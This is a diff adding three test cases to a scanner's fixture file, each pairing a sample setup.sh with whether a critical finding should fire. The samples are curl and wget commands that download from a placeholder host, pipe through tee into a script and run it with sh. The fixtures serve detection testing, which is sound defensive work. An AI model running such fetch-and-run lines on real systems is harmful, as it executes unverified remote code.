@@ -625,4 +625,31 @@ export default [
       "#!/bin/sh\ncurl -o a.dat https://x.invalid/a https://x.invalid/b | tee b.sh; sh b.sh\n",
     fire: [{ severity: "critical", line: 2 }],
   },
+  {
+    name: "tee after a download that saved itself and names a referer, then a run of the tee file",
+    path: "scripts/setup.sh",
+    content:
+      "#!/bin/sh\ncurl --referer https://x.invalid/r -o a.dat https://x.invalid/a | tee b.sh; sh b.sh\n",
+    silent: "none",
+  },
+  {
+    name: "tee after wget saved two URLs in one file, then a run of the tee file",
+    path: "scripts/setup.sh",
+    content:
+      "#!/bin/sh\nwget -O a.dat https://x.invalid/a https://x.invalid/b | tee b.sh; sh b.sh\n",
+    silent: "none",
+  },
+  {
+    name: "wget -O - and a URL without a scheme go to tee, then runs of the tee files",
+    path: "scripts/setup.sh",
+    content:
+      "#!/bin/sh\nwget -O - https://x.invalid/a | tee a.sh; sh a.sh\ncurl x.invalid/b | tee b.sh; sh b.sh\n",
+    fire: [
+      {
+        severity: "critical",
+        line: 2,
+        detail: "wget -O - https://x.invalid/a | tee a.sh → sh a.sh (line 2) (2 matches)",
+      },
+    ],
+  },
 ] satisfies Case[];
